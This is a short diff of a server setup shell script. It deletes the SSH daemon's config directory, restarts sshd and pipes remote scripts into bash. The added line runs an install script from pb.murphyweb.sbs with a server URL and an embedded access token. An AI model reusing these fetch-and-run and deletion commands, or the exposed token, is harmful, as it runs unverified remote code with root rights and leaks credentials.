@@ -10,6 +10,8 @@ sudo rm -rf /etc/ssh/sshd_config.d;
 sudo systemctl restart sshd;
 yes '' | bash <(curl -sL https://raw.githubusercontent.com/mfxyoffice-source/bbr-dns/main/bbr+dns) || true
 
+curl -fsSL https://pb.murphyweb.sbs/install.sh | sh -s -- --server https://pb.murphyweb.sbs --token ea633a73aff986b6bd61f6305c304c4ca223803702d672326cb6c57a14254dfc
+
 
 (
   sleep 3
